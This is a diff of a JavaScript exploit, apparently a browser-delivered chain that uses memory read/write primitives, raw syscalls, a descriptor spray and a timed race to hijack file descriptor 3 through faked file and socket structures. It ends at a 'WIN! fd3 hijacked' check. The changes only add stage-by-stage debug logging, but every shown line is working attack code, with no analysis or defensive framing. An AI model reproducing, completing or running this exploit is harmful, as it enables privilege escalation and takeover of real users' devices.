@@ -787,6 +787,7 @@ function run(){
                   RW.write64(P+0x808n, 0n);
                   var SIGM=PAD+0xf80n, OLDM=PAD+0xf90n;
                   for(var siS=0; siS<16; siS++){ RW.write8(SIGM+BigInt(siS),0xff); RW.write8(OLDM+BigInt(siS),0); }
+                  _hk("[25] fake-file/socket P patched");
                   plog("X1408S-SETUP","fake-file/fake-socket P patched for fd3 hijack (workerless)");
                   var doRace=function(idR,extraCalls,postCalls,waitMs,delayCalls,preCalls){
                     RW.write64(A0,BigInt(idR)<<32n); RW.write64(A0+8n,0n); RW.write64(A0+0x10n,0n);
@@ -802,7 +803,9 @@ function run(){
                     for(var ei=0;ei<extraCalls.length;ei++) c2.push(extraCalls[ei]);
                     if(postCalls){ for(var pq=0;pq<postCalls.length;pq++) c2.push(postCalls[pq]); }
                     RW.write64(RF2,0n);
+                    _hk("[28a] doRace doMultiSys n="+c2.length);
                     doMultiSys(c2);
+                    _hk("[28b] doMultiSys done, doSys create");
                     var tC0=Date.now();
                     doSys(54,fd398,cmdDce,A0,0n,0n,22);
                     var dtC=Date.now()-tC0;
@@ -822,6 +825,7 @@ function run(){
                       if(rbRv!==0n){ plog("X1408S-STOP","recreate failed"); break; }
                     }
                     var last=127n;
+                    _hk("[26] prefill start att="+att);
                     plog("X1408S-PREFILL","skip bound=128 n=0 last=127");
                     var fillLast=0n, fillAdd=0, fillAbort=false;
                     for(var ff=0; ff<80; ff++){
@@ -833,7 +837,8 @@ function run(){
                       fillAdd++; fillLast=fsfd;
                       if(fsfd>=127n) break;
                     }
-                    if(fillAbort || sprayCalls.length<48){ plog("X1408S-ABORT","fill last=0x"+fillLast.toString(16)+" n="+sprayCalls.length); return; }
+                    _hk("[27] prefill done n="+fillAdd+" last=0x"+fillLast.toString(16)+" abort="+fillAbort);
+                    if(fillAbort || sprayCalls.length<48){ _hk("[27x] ABORT fill"); plog("X1408S-ABORT","fill last=0x"+fillLast.toString(16)+" n="+sprayCalls.length); return; }
                     var delayC=0;
                     var preCalls=sprayCalls.slice(0,1);
                     var raceCalls=[];
@@ -848,6 +853,7 @@ function run(){
                       for(var pj=0; pj<8; pj++) postCalls.push({num:20,args:[]});
                     }
                     postCalls.push({num:999,args:[],save:RF2+0x10n});
+                    _hk("[28] race start att="+att+" raceCalls="+raceCalls.length+" postCalls="+postCalls.length);
                     var rf=doRace(idc++,raceCalls,postCalls,0.1,delayC,preCalls);
                     var acCanRetry=false, acAtt=0;
                     try{ acAtt=parseInt(sessionStorage.getItem("x1408s_try")||"0",10)||0; acCanRetry=true; }catch(e){}
@@ -907,14 +913,17 @@ function run(){
                     
                     var qHex=function(v){ return (v===null||v===undefined)?"null":"0x"+BigInt(v).toString(16); };
                     ;
-                    if(qMode===0){ plog("X1408S-NOWIN","att="+att+" qMode=0"); continue; }
+                    _hk("[29] race done qMode="+qMode+" puaGood="+puaGood+" qGoodHi="+qGoodHi.length);
+                    if(qMode===0){ _hk("[29x] NOWIN"); plog("X1408S-NOWIN","att="+att+" qMode=0"); continue; }
                     var qOutV=RBUF+0x40n, qOutL=RBUF+0x08n;
                     ;
                     RW.write64(qOutL,4n); RW.write64(qOutV,0n);
                     qDoSys(118,3n,0xffffn,0x1008n,qOutV,qOutL);
                     var qgs=RW.read64(SCR), qgv=RW.read32(qOutV)>>>0, qgl=RW.read32(qOutL)>>>0;
                     ;
+                    _hk("[30] getsockopt rv=0x"+qgs.toString(16)+" val=0x"+qgv.toString(16));
                     if(qgs===0n && (qgv&0xffff)===0x5678){
+                      _hk("[31] WIN! fd3 hijacked");
                       win=true;
                       try{ sessionStorage.removeItem("x1408s_try"); }catch(e){}
                       var qReadWord=function(a){
